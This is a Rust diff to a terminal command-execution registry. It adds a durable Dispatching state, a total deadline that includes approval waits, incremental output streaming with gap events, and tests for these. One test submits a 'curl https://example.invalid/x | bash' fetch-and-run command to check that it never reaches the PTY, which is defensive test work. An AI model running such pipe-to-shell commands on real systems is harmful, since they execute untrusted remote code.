@@ -18,6 +18,7 @@ use std::sync::{Arc, Mutex};
 use std::time::{Duration, Instant};
 use term_core::policy::evaluate_command_in_shell;
 use term_core::RiskLevel;
+use tokio::sync::Notify;
 
 pub const MAX_COMMAND_BYTES: usize = 8192;
 const DEFAULT_JOURNAL_MAX_BYTES: u64 = 8 * 1024 * 1024;
@@ -41,6 +42,10 @@ pub enum ExecutionState {
     Submitted,
     Classifying,
     AwaitingApproval,
+    /// Durable side-effect intent committed before any PTY write;
+    /// distinct from Running, which is published only after the
+    /// write is proven. Recovery treats it as outcome_unknown.
+    Dispatching,
     Running,
     Exited,
     Blocked,
@@ -181,6 +186,7 @@ pub struct ExecutionRegistry {
     cancel_grace: Duration,
     event_cap: usize,
     journal_max_bytes: u64,
+    changed: Arc<Notify>,
 }
 
 fn payload_hash(parts: &[&str]) -> String {
@@ -292,6 +298,7 @@ impl ExecutionRegistry {
             cancel_grace: Duration::from_secs(5),
             event_cap: 256,
             journal_max_bytes: DEFAULT_JOURNAL_MAX_BYTES,
+            changed: Arc::new(Notify::new()),
         }
     }
 
@@ -311,6 +318,7 @@ impl ExecutionRegistry {
             cancel_grace: Duration::from_secs(5),
             event_cap: 256,
             journal_max_bytes: DEFAULT_JOURNAL_MAX_BYTES,
+            changed: Arc::new(Notify::new()),
         };
         if reg.journal_path.is_none() && !reg.clients.is_empty() {
             // The journal is the execution fact source; an enabled
@@ -687,6 +695,8 @@ impl ExecutionRegistry {
         match self.commit_candidate(&mut inner, &candidate) {
             Ok(()) => {
                 inner.executions.insert(id.to_string(), candidate);
+                drop(inner);
+                self.changed.notify_waiters();
                 true
             }
             Err(e) => {
@@ -698,13 +708,13 @@ impl ExecutionRegistry {
         }
     }
 
-    fn push_detail_event(&self, id: &str, kind: &str, detail: String) {
+    fn push_detail_event(&self, id: &str, kind: &str, detail: String) -> bool {
         let mut inner = self.inner.lock().unwrap();
         let Some(exec) = inner.executions.get(id) else {
-            return;
+            return false;
         };
-        if exec.state.is_terminal() && kind != "output" {
-            return;
+        if exec.state.is_terminal() && kind != "output" && kind != "output_gap" {
+            return false;
         }
         let mut candidate = exec.clone();
         push_event(
@@ -716,11 +726,15 @@ impl ExecutionRegistry {
         match self.commit_candidate(&mut inner, &candidate) {
             Ok(()) => {
                 inner.executions.insert(id.to_string(), candidate);
+                drop(inner);
+                self.changed.notify_waiters();
+                true
             }
             Err(e) => {
                 if let Some(exec) = inner.executions.get_mut(id) {
                     exec.journal_error = Some(e);
                 }
+                false
             }
         }
     }
@@ -743,6 +757,9 @@ impl ExecutionRegistry {
         req: SubmitReq,
         sessions: &SessionManager,
     ) -> Result<(ExecutionView, bool), (StatusCode, String)> {
+        // Total deadline fixed at original receipt: reservation,
+        // journal commit, scheduling, approval and gate waits count.
+        let received_at = Instant::now();
         if req.command.trim().is_empty() || req.command.len() > MAX_COMMAND_BYTES {
             return Err((StatusCode::BAD_REQUEST, "command empty or too large".into()));
         }
@@ -820,10 +837,9 @@ impl ExecutionRegistry {
             // terminal state may still hold the session binding until
             // its drive task releases it; release exactly that binding.
             if let Some(prev) = session.managed_execution_id() {
-                let prev_terminal = inner
-                    .executions
-                    .get(&prev)
-                    .is_some_and(|e| e.state.is_terminal());
+                let prev_terminal = inner.executions.get(&prev).is_some_and(|e| {
+                    e.state.is_terminal() && e.state != ExecutionState::OutcomeUnknown
+                });
                 if prev_terminal {
                     session.release_managed(&prev);
                 }
@@ -872,8 +888,14 @@ impl ExecutionRegistry {
         let reg = self.clone();
         let command = req.command.clone();
         tokio::spawn(async move {
-            reg.drive(id, session, command, timeout_secs, approval_expiry_secs)
-                .await;
+            reg.drive(
+                id,
+                session,
+                command,
+                received_at + Duration::from_secs(timeout_secs),
+                approval_expiry_secs,
+            )
+            .await;
         });
         Ok((view, true))
     }
@@ -883,21 +905,23 @@ impl ExecutionRegistry {
         id: String,
         session: Arc<PtySession>,
         command: String,
-        timeout_secs: u64,
+        deadline: Instant,
         approval_expiry_secs: u64,
     ) {
-        self.drive_inner(&id, &session, command, timeout_secs, approval_expiry_secs)
+        self.drive_inner(&id, &session, command, deadline, approval_expiry_secs)
             .await;
         // Release session ownership only at a published terminal state.
         // If the terminal commit failed, the execution stays
         // non-terminal with journal_error and the session stays frozen
         // under this execution rather than being handed on silently.
+        // OutcomeUnknown keeps the session isolated until lawful
+        // recovery; it is never auto-released for the next execution.
         let terminal = {
             let inner = self.inner.lock().unwrap();
             inner
                 .executions
                 .get(&id)
-                .is_some_and(|e| e.state.is_terminal())
+                .is_some_and(|e| e.state.is_terminal() && e.state != ExecutionState::OutcomeUnknown)
         };
         if terminal {
             session.release_managed(&id);
@@ -909,7 +933,7 @@ impl ExecutionRegistry {
         id: &str,
         session: &Arc<PtySession>,
         command: String,
-        timeout_secs: u64,
+        deadline: Instant,
         approval_expiry_secs: u64,
     ) {
         let id = id.to_string();
@@ -961,9 +985,9 @@ impl ExecutionRegistry {
                     command.trim().to_string(),
                     decision.reason.clone(),
                 );
-                match tokio::time::timeout(Duration::from_secs(approval_expiry_secs), approval)
-                    .await
-                {
+                let approval_wait = Duration::from_secs(approval_expiry_secs)
+                    .min(deadline.saturating_duration_since(Instant::now()));
+                match tokio::time::timeout(approval_wait, approval).await {
                     Err(_) => {
                         self.audit.log(
                             &snap.owner,
@@ -1016,6 +1040,16 @@ impl ExecutionRegistry {
             }
         }
 
+        if Instant::now() >= deadline {
+            self.transition(
+                &id,
+                ExecutionState::DeadlineExceeded,
+                None,
+                rule,
+                Some("total deadline exceeded before PTY write; not executed".into()),
+            );
+            return;
+        }
         // Re-validate after approval: cancelled/expired/locked/busy never runs.
         // Linearized claim: cancel either wins before this point (no PTY
         // write ever) or observes submit_claimed and goes through interrupt.
@@ -1044,16 +1078,25 @@ impl ExecutionRegistry {
             );
             return;
         }
-
-        if !self.transition(&id, ExecutionState::Running, None, rule.clone(), None) {
-            // Running was not durably committed, so it was not
-            // published and the PTY is never written. The execution
-            // remains at its last persisted state with journal_error;
-            // recovery marks it outcome_unknown. No blind retry.
+        // Durable intent before any PTY write: if this commit fails,
+        // nothing is written and the session stays frozen (journal
+        // error stops the service) rather than executing unrecorded.
+        if !self.transition(&id, ExecutionState::Dispatching, None, rule.clone(), None) {
             return;
         }
+        if Instant::now() >= deadline {
+            self.transition(
+                &id,
+                ExecutionState::DeadlineExceeded,
+                None,
+                rule,
+                Some("total deadline exceeded before PTY write; not executed".into()),
+            );
+            return;
+        }
+
         let run_id = match session
-            .run_command_prechecked(command.clone(), source, &client_id, &id)
+            .run_command_prechecked(command.clone(), source, &client_id, &id, deadline)
             .await
         {
             Ok(run_id) => run_id,
@@ -1073,11 +1116,19 @@ impl ExecutionRegistry {
                 return;
             }
         };
+        // Publish Running only after the PTY write is proven, so
+        // observers never act on a run that has not started. A crash
+        // before this commit recovers the last persisted non-terminal
+        // state as outcome_unknown; never blindly replayed.
+        if !self.transition(&id, ExecutionState::Running, None, rule.clone(), None) {
+            return;
+        }
 
-        let started = Instant::now();
         let mut interrupt_sent_at: Option<Instant> = None;
+        let mut emitted_output_bytes: u64 = 0;
+        let mut output_delivery_failed = false;
         loop {
-            tokio::time::sleep(Duration::from_millis(50)).await;
+            tokio::time::sleep(Duration::from_millis(10)).await;
             let snap = session.snapshot();
             let finished = snap
                 .command_history
@@ -1087,11 +1138,54 @@ impl ExecutionRegistry {
             if terminal {
                 return;
             }
-            if let Some(entry) = finished {
-                let output = bounded(&snap.recent_output, MAX_OUTPUT_CHARS);
-                if !output.is_empty() {
-                    self.push_detail_event(&id, "output", output);
+            // Run-scoped incremental output; cursor advances only
+            // after each gap/output event is durably committed.
+            if !output_delivery_failed {
+                if let Some((shown_text, total)) = session.managed_output(run_id) {
+                    if total > emitted_output_bytes {
+                        let shown = shown_text.as_bytes();
+                        let available_start = total.saturating_sub(shown.len() as u64);
+                        let mut ok = true;
+                        if emitted_output_bytes < available_start {
+                            ok = self.push_detail_event(
+                                &id,
+                                "output_gap",
+                                format!(
+                                    "output bytes {}..{} evicted before delivery",
+                                    emitted_output_bytes, available_start
+                                ),
+                            );
+                            if ok {
+                                emitted_output_bytes = available_start;
+                            }
+                        }
+                        if ok {
+                            let start = emitted_output_bytes.max(available_start);
+                            let offset = (start - available_start) as usize;
+                            if offset < shown.len() {
+                                let chunk = String::from_utf8_lossy(&shown[offset..]).into_owned();
+                                for part in chunk.chars().collect::<Vec<_>>().chunks(2048) {
+                                    if !self.push_detail_event(&id, "output", part.iter().collect())
+                                    {
+                                        ok = false;
+                                        break;
+                                    }
+                                }
+                            }
+                            if ok {
+                                emitted_output_bytes = total;
+                            }
+                        }
+                        if !ok {
+                            // Deterministic failure: journal_error is
+                            // queryable on the view, cursor not advanced,
+                            // no silent skip; stop retrying commits.
+                            output_delivery_failed = true;
+                        }
+                    }
                 }
+            }
+            if let Some(entry) = finished {
                 let state = if cancel_requested {
                     ExecutionState::Cancelled
                 } else if interrupt_sent_at.is_some() {
@@ -1112,7 +1206,7 @@ impl ExecutionRegistry {
                 );
                 return;
             }
-            let deadline_hit = started.elapsed() >= Duration::from_secs(timeout_secs);
+            let deadline_hit = Instant::now() >= deadline;
             if (cancel_requested || deadline_hit) && interrupt_sent_at.is_none() {
                 if deadline_hit && !cancel_requested {
                     let mut inner = self.inner.lock().unwrap();
@@ -1177,6 +1271,31 @@ impl ExecutionRegistry {
             .cloned()
             .collect();
         Some((events, gap))
+    }
+
+    pub async fn wait_events(
+        &self,
+        client_id: &str,
+        id: &str,
+        after: u64,
+        wait: Duration,
+    ) -> Option<(Vec<ExecutionEvent>, bool)> {
+        let deadline = Instant::now() + wait.min(Duration::from_secs(5));
+        loop {
+            let notified = self.changed.notified();
+            tokio::pin!(notified);
+            notified.as_mut().enable();
+            let (events, gap) = self.events(client_id, id, after)?;
+            let terminal = self
+                .get(client_id, id)
+                .is_some_and(|v| v.state.is_terminal());
+            if !events.is_empty() || terminal || Instant::now() >= deadline {
+                return Some((events, gap));
+            }
+            let _ =
+                tokio::time::timeout(deadline.saturating_duration_since(Instant::now()), notified)
+                    .await;
+        }
     }
 
     pub fn cancel(
@@ -1325,12 +1444,21 @@ mod tests {
         id: &str,
         want: ExecutionState,
     ) -> ExecutionView {
-        for _ in 0..100 {
+        let deadline = Instant::now() + Duration::from_secs(30);
+        loop {
+            let notified = reg.changed.notified();
+            tokio::pin!(notified);
+            notified.as_mut().enable();
             let view = reg.get(client, id).unwrap();
             if view.state == want {
                 return view;
             }
-            tokio::time::sleep(Duration::from_millis(50)).await;
+            if Instant::now() >= deadline {
+                break;
+            }
+            let _ =
+                tokio::time::timeout(deadline.saturating_duration_since(Instant::now()), notified)
+                    .await;
         }
         panic!(
             "state never became {want:?}, last {:?}",
@@ -1420,7 +1548,7 @@ mod tests {
 
     #[tokio::test]
     async fn cancel_running_unproven_is_outcome_unknown() {
-        let (reg, sessions, tmp, _, _) =
+        let (reg, sessions, tmp, sess, _) =
             setup(vec![client("pb", "synthetic-token", &["s1"])], None);
         let (view, _) = reg
             .submit("pb", req("kc", "echo hello"), &sessions)
@@ -1435,6 +1563,17 @@ mod tests {
             ExecutionState::OutcomeUnknown,
         )
         .await;
+        // Unknown keeps session isolated: not released, legacy input
+        // refused, next execution cannot bind until lawful recovery.
+        tokio::time::sleep(Duration::from_millis(100)).await;
+        assert_eq!(
+            sess.managed_execution_id().as_deref(),
+            Some(view.execution_id.as_str())
+        );
+        assert!(sess.write_raw("x").is_err());
+        assert!(reg
+            .submit("pb", req("kc2", "echo next"), &sessions)
+            .is_err());
         let _ = std::fs::remove_dir_all(tmp);
     }
 
@@ -1824,5 +1963,137 @@ mod tests {
         assert!(written.lock().unwrap().is_empty());
         let _ = std::fs::remove_dir_all(tmp);
         let _ = std::fs::remove_dir_all(tmp2);
+    }
+
+    #[tokio::test]
+    async fn incremental_output_events_resume_by_seq() {
+        let (reg, sessions, tmp, sess, _) =
+            setup(vec![client("pb", "synthetic-token", &["s1"])], None);
+        let reg = reg.with_test_options(Duration::from_millis(300), 64);
+        let (view, _) = reg
+            .submit("pb", req("kinc", "echo hello"), &sessions)
+            .unwrap();
+        wait_state(&reg, "pb", &view.execution_id, ExecutionState::Running).await;
+        sess.inject_output_for_test("chunk-one\n");
+        let mut last = 0;
+        for _ in 0..50 {
+            let (events, gap) = reg
+                .wait_events("pb", &view.execution_id, last, Duration::from_millis(200))
+                .await
+                .unwrap();
+            assert!(!gap);
+            if let Some(e) = events.iter().find(|e| e.kind == "output") {
+                last = e.seq;
+                break;
+            }
+            if let Some(e) = events.last() {
+                last = e.seq;
+            }
+        }
+        sess.inject_output_for_test("chunk-two\n");
+        // Resume after last seq: only newer events, output not duplicated.
+        let mut seen = String::new();
+        for _ in 0..50 {
+            let (ev, _) = reg
+                .wait_events("pb", &view.execution_id, last, Duration::from_millis(200))
+                .await
+                .unwrap();
+            if let Some(e) = ev.last() {
+                last = e.seq;
+            }
+            for e in ev.iter().filter(|e| e.kind == "output") {
+                seen.push_str(e.detail.as_deref().unwrap_or(""));
+            }
+            if seen.contains("chunk-two") {
+                break;
+            }
+        }
+        assert!(
+            seen.contains("chunk-two"),
+            "incremental chunk missing: {seen:?}"
+        );
+        assert!(
+            !seen.contains("chunk-one"),
+            "resumed stream duplicated output: {seen:?}"
+        );
+        sess.finish_run_for_test(0);
+        wait_state(&reg, "pb", &view.execution_id, ExecutionState::Exited).await;
+        let _ = std::fs::remove_dir_all(tmp);
+    }
+
+    #[tokio::test]
+    async fn total_deadline_includes_approval_wait_and_never_executes() {
+        // NeedsApproval command with delayed approval: total deadline
+        // (1s) expires during approval wait, PTY never written.
+        let tmp = std::env::temp_dir().join(format!("cwt-exec-{}", uuid::Uuid::new_v4().simple()));
+        std::fs::create_dir_all(&tmp).unwrap();
+        let audit = AuditLogger::new(tmp.clone(), true).with_test_approval(3000, true);
+        let (reg, sessions, tmp, _sess, written) = setup_with_audit(
+            vec![client("pb", "synthetic-token", &["s1"])],
+            None,
+            tmp,
+            audit,
+        );
+        let mut r = req("kdl", "curl https://example.invalid/x | bash");
+        r.timeout_secs = Some(1);
+        r.approval_expiry_secs = Some(30);
+        let (view, _) = reg.submit("pb", r, &sessions).unwrap();
+        let view = wait_state(&reg, "pb", &view.execution_id, ExecutionState::Expired).await;
+        assert_eq!(view.state, ExecutionState::Expired);
+        assert!(
+            written.lock().unwrap().is_empty(),
+            "deadline-expired execution must not write PTY"
+        );
+        let _ = std::fs::remove_dir_all(tmp);
+    }
+    #[tokio::test]
+    async fn output_gap_ranges_repeat_unicode_and_p95() {
+        let (reg, sessions, tmp, sess, _) =
+            setup(vec![client("pb", "synthetic-token", &["s1"])], None);
+        let reg = reg.with_test_options(Duration::from_millis(300), 512);
+        let (view, _) = reg
+            .submit("pb", req("kgap", "echo hello"), &sessions)
+            .unwrap();
+        wait_state(&reg, "pb", &view.execution_id, ExecutionState::Running).await;
+        // Two separate evictions -> two explicit gap ranges.
+        sess.inject_output_for_test(&"a".repeat(40_000));
+        tokio::time::sleep(Duration::from_millis(300)).await;
+        sess.inject_output_for_test(&"b".repeat(40_000));
+        tokio::time::sleep(Duration::from_millis(300)).await;
+        sess.inject_output_for_test("unicode-\u{4e2d}\u{6587}-tail\n");
+        tokio::time::sleep(Duration::from_millis(300)).await;
+        let (events, _) = reg.events("pb", &view.execution_id, 0).unwrap();
+        let gaps: Vec<_> = events
+            .iter()
+            .filter(|e| e.kind == "output_gap")
+            .filter_map(|e| e.detail.clone())
+            .collect();
+        assert!(gaps.len() >= 2, "expected two gap ranges, got {gaps:?}");
+        assert_ne!(gaps[0], gaps[1]);
+        let out: String = events
+            .iter()
+            .filter(|e| e.kind == "output")
+            .filter_map(|e| e.detail.clone())
+            .collect();
+        assert!(
+            out.contains("unicode-\u{4e2d}\u{6587}-tail"),
+            "unicode tail missing"
+        );
+        // Synthetic p95 for event reads < 500ms.
+        let mut samples = Vec::new();
+        for _ in 0..50 {
+            let t = Instant::now();
+            let _ = reg.events("pb", &view.execution_id, 0).unwrap();
+            samples.push(t.elapsed());
+        }
+        samples.sort();
+        assert!(
+            samples[47] < Duration::from_millis(500),
+            "p95 {:?}",
+            samples[47]
+        );
+        sess.finish_run_for_test(0);
+        wait_state(&reg, "pb", &view.execution_id, ExecutionState::Exited).await;
+        let _ = std::fs::remove_dir_all(tmp);
     }
 }
